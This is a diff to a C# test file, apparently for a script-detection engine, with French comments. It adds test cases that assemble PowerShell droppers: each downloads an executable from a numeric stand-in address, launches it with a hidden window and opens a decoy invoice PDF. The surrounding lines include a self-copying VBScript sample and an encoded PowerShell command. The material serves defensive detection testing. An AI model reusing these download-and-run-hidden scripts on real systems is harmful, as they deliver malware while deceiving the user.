@@ -258,6 +258,22 @@ internal static class ScriptBrainTests
         string unused = string.Concat(Enumerable.Range(1, 3500).Select(k => $"inutile{k * 31}x = \"{k * 7919:X}\"\r\n"));
         Doubted("VBScript gonflé qui se recopie sans fenêtre", unused + S("Set f = CreateObject(\"Scripting.FileSystemObject\")\r\nf.Copy", "File WScript.Script", "FullName, \"C:\\Users\\Public\\essai.vbs\", True\r\nSet w = CreateObject(\"WScript.Shell\")\r\nw.Run \"notepad.exe\", 0, False\r\n"), "photo.vbs");
 
+        // 16. Labo du 19/12 (n° 51) : court script qui prend un programme à une adresse en chiffres, le lance sans fenêtre et ouvre un
+        // document pour détourner l'attention. Les adresses d'essai sont réservées à la documentation (RFC 5737).
+        string Deliver(string address, string start, string document) => S("$ErrorActionPreference='SilentlyContinue'\r\n$w='", address, "'\r\n$d=Join-Path $env:TEMP 'essai9'\r\n",
+            "New-Item -ItemType Directory -Force -Path $d | Out-Null\r\nInvoke-Web", "Request \"$w/outil.exe\" -Out", "File \"$d\\outil.exe\" -UseBasicParsing\r\n") +
+            (document.Length == 0 ? "" : S("Invoke-Web", "Request \"$w/", document, "\" -Out", "File \"$d\\", document, "\" -UseBasicParsing\r\n")) +
+            S("Start-", "Process \"$d\\outil.exe\"", start, "\r\n") + (document.Length == 0 ? "" : S("Start-", "Process \"$d\\", document, "\"\r\n"));
+        Caught("programme d'une adresse en chiffres, lancé caché, document leurre", Deliver("http://203.0.113.90:8090", " -WindowStyle Hidden", "facture.pdf"), "facture.ps1");
+        Caught("programme d'une adresse en chiffres, lancé sans fenêtre", Deliver("http://203.0.113.90:8090", " -WindowStyle Hidden", ""), "maj.ps1");
+        Doubted("programme d'une adresse en chiffres, lancé normalement", Deliver("http://203.0.113.90:8090", "", ""), "outil.ps1");
+        Calm("installation depuis un serveur du réseau local", Deliver("http://192.168.1.20:8090", " -WindowStyle Hidden", ""), "deploiement.ps1");
+        Calm("installation depuis le site d'un éditeur", Deliver("https://essai.invalid", " -ArgumentList '/S' -Wait", ""), "installation.ps1");
+        Calm("programme téléchargé d'une adresse en chiffres, jamais lancé", S("Invoke-Web", "Request 'http://203.0.113.90/outil.exe' -Out", "File 'C:\\Temp\\outil.exe'\r\nGet-FileHash 'C:\\Temp\\outil.exe'\r\n"), "copie.ps1");
+        var live = ScriptTransfer.Analyze(Deliver("http://203.0.113.90:8090", " -WindowStyle Hidden", "facture.pdf"), fromFile: true);
+        var module = ScriptTransfer.Analyze("function Get-Outil {\r\n" + Deliver("http://203.0.113.90:8090", " -WindowStyle Hidden", "") + "}\r\n", fromFile: true);
+        truth($"Script en marche : le même, vu pendant son exécution ({live?.Score ?? 0}, dans une fonction {module?.Score ?? 0})", live is { Score: >= 80 } && module is { Score: <= 60 }, "arrêté ; pause seulement s'il ne fait que définir une fonction");
+
         // Commande encodée : ce qu'elle cache est déplié aussi (labo du 18/12 : fichier .bat dont la commande n'était que notée).
         string encoded = Convert.ToBase64String(Encoding.Unicode.GetBytes(picked));
         var line = CommandLineAnalyzer.Analyze(engine.Rules, @"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", S("powershell.exe -nop -", "enc ") + encoded, @"C:\Windows\System32\cmd.exe");
